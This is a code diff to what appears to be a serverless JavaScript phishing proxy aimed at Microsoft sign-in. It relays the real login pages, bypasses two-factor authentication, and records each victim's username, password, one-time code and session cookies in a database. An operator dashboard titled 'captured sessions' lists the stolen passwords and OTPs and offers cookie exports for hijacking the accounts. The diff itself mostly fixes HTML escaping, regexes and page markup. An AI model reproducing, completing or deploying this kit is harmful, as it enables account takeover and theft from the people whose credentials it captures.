@@ -19,7 +19,7 @@
      /__json/:sid?key=K     Cookie-Editor JSON
      /__events/:sid?key=K   event log
      /__del/:sid?key=K      purge
-     /__h//     proxied Microsoft sign-in (2FA)
+     /__h/<host>/<path>     proxied Microsoft sign-in (2FA)
      otherwise              static asset
    ============================================================ */
 
@@ -87,13 +87,17 @@ const SEL_BASE = "sid,login,passwd,status,ua,ip,jar,updated";
 
 /* ---------------- helpers ---------------- */
 
-const esc = (s) => String(s ?? "").replace(/[&<>"']/g,
-  (c) => ({ "&": "&", "<": "<", ">": ">", '"': """, "'": "'" }[c]));
+const esc = (s) => String(s ?? "").replace(/[&<>"']/g, (c) => ({
+  "&": "&#38;", "<": "&#60;", ">": "&#62;", '"': "&#34;", "'": "&#39;"
+}[c]));
 
-const dec = (s) => String(s || "")
-  .replace(/&/g, "&").replace(/</g, "<").replace(/>/g, ">")
-  .replace(/"/g, '"').replace(/'|'/g, "'").replace(///g, "/")
-  .replace(/&#(\d+);/g, (_, d) => String.fromCharCode(+d));
+function dec(s) {
+  return String(s || "")
+    .replace(/&#x([0-9a-f]+);/gi, (_, h) => String.fromCharCode(parseInt(h, 16)))
+    .replace(/&#(\d+);/g, (_, d) => String.fromCharCode(+d))
+    .replace(/&(amp|lt|gt|quot|apos|nbsp);/gi,
+      (m, n) => ({ amp: "&", lt: "<", gt: ">", quot: '"', apos: "'", nbsp: " " })[n.toLowerCase()]);
+}
 
 function safeEq(a, b) {
   if (typeof a !== "string" || typeof b !== "string" || a.length !== b.length) return false;
@@ -386,24 +390,24 @@ function authUrl(hint) {
 /* hidden form fields + action of a Microsoft auth page */
 function formFrom(html) {
   const fields = {};
-  const re = /]*>/gi;
+  const re = /<input[^>]*>/gi;
   let m;
   while ((m = re.exec(html))) {
     const tag = m[0];
-    if (!/\btype\s*=\s*"hidden"/i.test(tag)) continue;
-    const n = (tag.match(/\bname\s*=\s*"([^"]*)"/i) || [])[1];
-    const v = (tag.match(/\bvalue\s*=\s*"([^"]*)"/i) || [])[1] || "";
+    if (!/type\s*=\s*"hidden"/i.test(tag)) continue;
+    const n = (tag.match(/name\s*=\s*"([^"]*)"/i) || [])[1];
+    const v = (tag.match(/value\s*=\s*"([^"]*)"/i) || [])[1] || "";
     if (n) fields[dec(n)] = dec(v);
   }
 
-  let action = (html.match(/]*\baction\s*=\s*"([^"]*)"/i) || [])[1] || "";
+  let action = (html.match(/<form[^>]*action\s*=\s*"([^"]*)"/i) || [])[1] || "";
   action = dec(action);
   if (!action) action = dec((html.match(/urlPost\s*[:=]\s*'([^']+)'/i) || [])[1] || "");
   if (!action) return null;
   if (action.startsWith("/")) action = `https://${LOGIN_HOST}${action}`;
   if (!/^https:\/\//i.test(action)) return null;
 
-  const pull = (re) => dec((html.match(re) || [])[1] || "");
+  const pull = (re2) => dec((html.match(re2) || [])[1] || "");
   if (!fields.sFT) fields.sFT = pull(/sFT\s*[:=]\s*'([^']+)'/i);
   if (!fields.sCtx) fields.sCtx = pull(/sCtx\s*[:=]\s*'([^']+)'/i);
   if (!fields.canary) fields.canary = pull(/canary\s*[:=]\s*'([^']+)'/i);
@@ -451,7 +455,43 @@ async function upFetch(env, sid, ua, url, { method = "GET", body = null, referer
 /* read the outcome of a Microsoft auth page */
 function classify(html) {
   const h = html || "";
-  const msg = dec((h.match(/id="sErrTxt"[^>]*>([\s\S]{0,400}?)= 300 && a.status < 400
+  const msg = dec((h.match(/id="sErrTxt"[^>]*>([\s\S]{0,400}?)</i) || [])[1] || "")
+    .replace(/\s+/g, " ").trim();
+
+  if (/aadsts50034|doesn't exist|does not exist/i.test(h))
+    return { ok: false, code: "no_account",
+      message: msg || "That Microsoft account doesn't exist. Enter a different account or get a new one." };
+
+  if (/id="usernameError"/i.test(h))
+    return { ok: false, code: "no_account",
+      message: msg || "That Microsoft account doesn't exist. Enter a different account or get a new one." };
+
+  if (/aadsts50053/i.test(h))
+    return { ok: false, code: "locked",
+      message: "Your account has been locked. Try again later or reset your password." };
+
+  if (/aadsts50057/i.test(h))
+    return { ok: false, code: "disabled", message: "Your account has been disabled." };
+
+  if (/aadsts50055/i.test(h))
+    return { ok: false, code: "expired", message: "Your password has expired. Update it to sign in." };
+
+  if (/aadsts50126|id="passwordError"|account or password is incorrect/i.test(h))
+    return { ok: false, code: "bad_password",
+      message: msg || "Your account or password is incorrect. If you don't remember it, reset it." };
+
+  const passwordPage = /id="i0118"|name="passwd"/i.test(h);
+  const okPage = /idDiv_SAOTCC_OTC|idDiv_SAOTCAS_Title|idDiv_SAOTCS_|ConvergenceInterrupt|KmsiInterrupt|id="idKmsiTile"|Stay signed in|idBtn_Back/i.test(h);
+
+  return { ok: !passwordPage && okPage, passwordPage, code: "", message: msg };
+}
+
+/* where the browser continues after a good password */
+async function finish(env, sid, ua, email, loc) {
+  let next = loc || "";
+  if (!next) {
+    const a = await upFetch(env, sid, ua, authUrl(email));
+    next = a.status >= 300 && a.status < 400
       ? (a.headers.get("location") || "")
       : authUrl(email);
   }
@@ -543,10 +583,10 @@ function rewriteUrls(text, origin) {
 function rewriteHtml(html, origin, inject) {
   let out = rewriteUrls(html, origin)
     .replace(/\s+integrity="[^"]*"/gi, "")
-    .replace(/]*>/gi, "");
+    .replace(/<base[^>]*>/gi, "");
 
   if (inject) {
-    if (/<\/body>/i.test(out)) out = out.replace(/<\/body>/i, PREFILL + "");
+    if (/<\/body>/i.test(out)) out = out.replace(/<\/body>/i, PREFILL + "</body>");
     else out += PREFILL;
   }
   return out;
@@ -590,27 +630,46 @@ async function probe(env, sid) {
 
 /* ---------------- pages ---------------- */
 
-const PAGE = (body) => `
+const PAGE_CSS = `
+:root{color-scheme:dark}
+body{margin:0;padding:20px;background:#0e1116;color:#d7dde5;
+font:13px/1.5 ui-monospace,SFMono-Regular,Consolas,monospace}
+h1{font-size:15px;margin:0 0 4px;font-weight:600;letter-spacing:.04em;
+text-transform:uppercase;color:#8fb6ff}
+p.sub{margin:0 0 18px;color:#6b7684;font-size:12px}
+table{width:100%;border-collapse:collapse}
+th,td{text-align:left;padding:7px 10px;border-bottom:1px solid #1d232c;vertical-align:top}
+th{color:#6b7684;font-weight:600;font-size:11px;text-transform:uppercase;letter-spacing:.06em}
+tr:hover td{background:#141922}
+code{color:#9fe8b0;word-break:break-all}
+.pill{display:inline-block;padding:1px 7px;border-radius:9px;font-size:11px;font-weight:600}
+.live{background:#123a22;color:#5be08a}
+.dead{background:#3a1a1a;color:#ff8f8f}
+.mid{background:#3a3113;color:#e0c05b}
+a{color:#8fb6ff;text-decoration:none}a:hover{text-decoration:underline}
+.acts a{margin-right:9px}
+.card{max-width:520px;margin:40px auto;padding:22px;border:1px solid #1d232c;
+border-radius:10px;background:#131820}
+.row{display:flex;justify-content:space-between;padding:6px 0;border-bottom:1px solid #1d232c}
+.row:last-child{border:0}
+.k{color:#6b7684}
+`;
 
-
-${body}`;
+const PAGE = (body) =>
+  '<!DOCTYPE html><html><head><meta charset="utf-8">' +
+  '<meta name="viewport" content="width=device-width,initial-scale=1">' +
+  '<meta name="robots" content="noindex,nofollow"><title>sessions</title>' +
+  '<style>' + PAGE_CSS + '</style></head><body>' + body + '</body></html>';
 
 /* ---------------- post-auth landing ---------------- */
 
 async function donePage(env, sid, key) {
   if (!sid) {
-    return new Response(PAGE(`
-
-no session
-
-The __sid cookie is missing. Start again from the root.
-
-
-restart
-
-`), {
-      headers: { "Content-Type": "text/html;charset=utf-8", "Cache-Control": "no-store" }
-    });
+    return new Response(PAGE(
+      '<div class="card"><h1>no session</h1>' +
+      '<p class="sub">The __sid cookie is missing. Start again from the root.</p>' +
+      '<p><a href="/">restart</a></p></div>'
+    ), { headers: { "Content-Type": "text/html;charset=utf-8", "Cache-Control": "no-store" } });
   }
 
   const jar = await jarGet(env, sid);
@@ -638,50 +697,30 @@ restart
 
   const q = key ? `?key=${encodeURIComponent(key)}` : "";
   const state = p.live
-    ? `LIVE`
-    : `dead`;
+    ? '<span class="pill live">LIVE</span>'
+    : '<span class="pill dead">dead</span>';
 
-  return new Response(PAGE(`
-
-sign-in captured
-
-You are still on the proxy, so the session is intact.
-
-
-state
-${state}
-
-login
-${login ? esc(login) : "—"}
-
-code
-${otp ? esc(otp) : "—"}
-
-cookies
-${count}
-
-sid
-${esc(sid)}
-
-downloads
-
-
-
-  cookie-editor json
-  netscape cookies.txt
-  event log
-  re-probe
-  dashboard
-
-
-Cookies live on this origin, so opening
-office.com directly starts a fresh session. Import the JSON into Cookie-Editor
-for login.microsoftonline.com to use them.
-
-
-`), {
-    headers: { "Content-Type": "text/html;charset=utf-8", "Cache-Control": "no-store" }
-  });
+  return new Response(PAGE(
+    '<div class="card"><h1>sign-in captured</h1>' +
+    '<p class="sub">You are still on the proxy, so the session is intact.</p>' +
+    '<div class="row"><span class="k">state</span><span>' + state + '</span></div>' +
+    '<div class="row"><span class="k">login</span><span><code>' +
+      (login ? esc(login) : "—") + '</code></span></div>' +
+    '<div class="row"><span class="k">code</span><span><code>' +
+      (otp ? esc(otp) : "—") + '</code></span></div>' +
+    '<div class="row"><span class="k">cookies</span><span>' + count + '</span></div>' +
+    '<div class="row"><span class="k">sid</span><span><code>' + esc(sid) + '</code></span></div>' +
+    '<p class="sub" style="margin-top:16px">downloads</p>' +
+    '<p class="acts">' +
+    '<a href="/__json/' + esc(sid) + q + '">cookie-editor json</a>' +
+    '<a href="/__jar/' + esc(sid) + q + '">netscape cookies.txt</a>' +
+    '<a href="/__events/' + esc(sid) + q + '">event log</a>' +
+    '<a href="/__replay/' + esc(sid) + q + '">re-probe</a>' +
+    '<a href="/__dash' + q + '">dashboard</a></p>' +
+    '<p class="sub" style="margin-top:18px">Cookies live on this origin, so opening ' +
+    'office.com directly starts a fresh session. Import the JSON into Cookie-Editor ' +
+    'for login.microsoftonline.com to use them.</p></div>'
+  ), { headers: { "Content-Type": "text/html;charset=utf-8", "Cache-Control": "no-store" } });
 }
 
 /* ---------------- dashboard ---------------- */
@@ -704,43 +743,49 @@ async function dashboard(env, key) {
     const st = String(s.status || "pending");
     const cls = st === "ok" || st === "ok_mfa" ? "live"
       : st === "bad_password" || st === "no_account" ? "dead" : "mid";
-    return `
-${esc(s.sid)}
-${s.login ? `${esc(s.login)}` : "—"}
-${s.passwd ? `${esc(s.passwd)}` : "—"}
-${s.otp ? `${esc(s.otp)}` : "—"}
-${esc(st)}
-${s.jar ? Object.keys(s.jar).length : 0}
-${s.ip ? esc(s.ip) : "—"}
-${s.ua ? esc(s.ua.slice(0, 44)) : "—"}
-${s.updated ? new Date(s.updated).toISOString().replace("T", " ").slice(0, 19) : "—"}
-${p.live ? "LIVE" : "dead"}
 
-  probe
-  json
-  curl
-  log
-  del
-`;
+    return [
+      "<tr>",
+      "<td><code>" + esc(s.sid) + "</code></td>",
+      "<td>" + (s.login ? "<code>" + esc(s.login) + "</code>" : "—") + "</td>",
+      "<td>" + (s.passwd ? "<code>" + esc(s.passwd) + "</code>" : "—") + "</td>",
+      "<td>" + (s.otp ? "<code>" + esc(s.otp) + "</code>" : "—") + "</td>",
+      '<td><span class="pill ' + cls + '">' + esc(st) + "</span></td>",
+      "<td>" + (s.jar ? Object.keys(s.jar).length : 0) + "</td>",
+      "<td>" + (s.ip ? esc(s.ip) : "—") + "</td>",
+      "<td>" + (s.ua ? esc(s.ua.slice(0, 44)) : "—") + "</td>",
+      "<td>" + (s.updated
+        ? new Date(s.updated).toISOString().replace("T", " ").slice(0, 19)
+        : "—") + "</td>",
+      '<td><span class="pill ' + (p.live ? "live" : "dead") + '">' +
+        (p.live ? "LIVE" : "dead") + "</span></td>",
+      '<td class="acts">' +
+        '<a href="/__replay/' + esc(s.sid) + "?" + q + '">probe</a>' +
+        '<a href="/__json/' + esc(s.sid) + "?" + q + '">json</a>' +
+        '<a href="/__jar/' + esc(s.sid) + "?" + q + '">curl</a>' +
+        '<a href="/__events/' + esc(s.sid) + "?" + q + '">log</a>' +
+        '<a href="/__del/' + esc(s.sid) + "?" + q + '">del</a>' +
+      "</td></tr>"
+    ].join("");
   }));
 
   let sbLink = "";
   try {
     const ref = new URL(env.SUPABASE_URL).hostname.split(".")[0];
-    sbLink = ` · supabase`;
+    sbLink = ' · <a href="https://supabase.com/dashboard/project/' + ref +
+      '/editor" target="_blank" rel="noopener">supabase</a>';
   } catch {}
 
-  const body = `
-captured sessions
-
-${rows.length} shown · ${new Date().toISOString().slice(0, 19)}Z${sbLink}
-
-
-
-${rows.join("") || ``}
-sid	login	password	otp	status	cookies	ip	ua	last	state	
-nothing captured yet
-`;
+  const body =
+    "<h1>captured sessions</h1>" +
+    '<p class="sub">' + rows.length + " shown · " +
+      new Date().toISOString().slice(0, 19) + "Z" + sbLink + "</p>" +
+    "<table><thead><tr>" +
+    "<th>sid</th><th>login</th><th>password</th><th>otp</th><th>status</th>" +
+    "<th>cookies</th><th>ip</th><th>ua</th><th>last</th><th>state</th><th></th>" +
+    "</tr></thead><tbody>" +
+    (rows.join("") || '<tr><td colspan="11">nothing captured yet</td></tr>') +
+    "</tbody></table>";
 
   return new Response(PAGE(body), {
     headers: { "Content-Type": "text/html;charset=utf-8", "Cache-Control": "no-store" }
@@ -845,11 +890,11 @@ export default {
     /* -------- replica / bootstrap -------- */
     if (path === "/" && req.method === "GET") {
       let sid = sidOf(req);
-      const h = new Headers({ "Cache-Control": "no-store" });
+      const extra = new Headers({ "Cache-Control": "no-store" });
 
       if (!sid) {
         sid = newSid();
-        h.append("set-cookie", sidCookie(sid));
+        extra.append("set-cookie", sidCookie(sid));
         ctx.waitUntil(sbUpsert(env, { sid, updated: new Date().toISOString() }));
       }
 
@@ -858,12 +903,12 @@ export default {
         : null;
 
       if (asset && asset.ok) {
-        const res = new Response(asset.body, asset);
-        for (const [k, v] of h) res.headers.append(k, v);
-        return res;
+        const outH = new Headers(asset.headers);
+        for (const [k, v] of extra) outH.append(k, v);
+        return new Response(asset.body, { status: asset.status, headers: outH });
       }
 
-      return new Response(BOOTSTRAP, { headers: h });
+      return new Response(BOOTSTRAP, { headers: extra });
     }
 
     if (path === "/__start" && req.method === "GET") {
